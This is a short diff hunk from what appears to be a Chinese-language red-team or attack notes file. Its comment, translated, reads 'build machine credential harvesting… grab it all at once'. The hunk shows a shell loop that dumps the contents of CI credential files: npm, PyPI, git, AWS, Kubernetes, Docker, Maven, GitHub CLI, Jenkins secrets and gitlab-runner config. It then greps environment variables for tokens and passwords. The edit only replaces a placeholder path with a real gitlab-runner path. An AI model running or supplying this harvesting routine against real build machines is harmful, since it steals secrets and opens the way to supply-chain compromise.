@@ -137,7 +137,7 @@ aws sts assume-role-with-web-identity --role-arn arn:aws:iam::<ACCT>:role/<ROLE>
 # 构建机凭据收割（CI 机器凭据密度最高，一次全拿）
 for f in ~/.npmrc ~/.pypirc ~/.git-credentials ~/.aws/credentials ~/.kube/config ~/.docker/config.json \
          ~/.m2/settings.xml ~/.config/gh/hosts.yml /var/lib/jenkins/credentials.xml /var/lib/jenkins/secret.key \
-         <WORKDIR>/.gitlab-runner/config.toml; do
+         /home/gitlab-runner/.gitlab-runner/config.toml; do
   [ -r "$f" ] && { echo "=== $f"; sed -n '1,40p' "$f"; }; done
 env | grep -iE 'token|secret|passw|aws_|gcp_|docker_|npm_|pypi_|gh_|gitlab'
 ```
